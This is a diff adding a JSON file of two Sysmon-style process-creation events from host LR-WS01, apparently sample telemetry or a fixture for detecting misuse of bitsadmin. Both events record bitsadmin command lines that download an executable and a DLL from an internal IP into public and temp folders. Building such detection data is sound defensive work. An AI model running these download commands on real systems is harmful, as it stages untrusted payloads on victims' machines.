@@ -1,0 +1,18 @@
+[
+  {
+    "EventID": 1,
+    "Computer": "LR-WS01.lotus.internal",
+    "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+    "CommandLine": "bitsadmin /transfer myjob /download /priority high http://10.20.40.10/p.exe C:\\Users\\Public\\p.exe",
+    "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+    "OriginalFileName": "bitsadmin.exe"
+  },
+  {
+    "EventID": 1,
+    "Computer": "LR-WS01.lotus.internal",
+    "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+    "CommandLine": "bitsadmin.exe /addfile job http://10.20.40.10/x.dll C:\\Temp\\x.dll",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "OriginalFileName": "bitsadmin.exe"
+  }
+]
